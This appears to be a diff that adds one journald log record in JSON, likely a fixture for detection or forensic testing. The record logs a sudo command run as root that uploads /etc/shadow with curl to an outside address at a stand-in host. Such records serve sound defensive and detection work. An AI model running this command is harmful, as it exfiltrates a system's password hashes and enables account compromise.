@@ -1,0 +1,13 @@
+{
+  "timestamp": "2026-12-19T02:49:03Z",
+  "event_id": "journal:1a2d6e81b05f4a2c7d93e6f0",
+  "source": "journald",
+  "host": "vps",
+  "identifier": "sudo",
+  "unit": "session-14.scope",
+  "pid": 60402,
+  "message": "sudo[60402]:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -s -T /etc/shadow https://198.51.100.23/drop",
+  "uid": 0,
+  "comm": "sudo",
+  "transport": "syslog"
+}
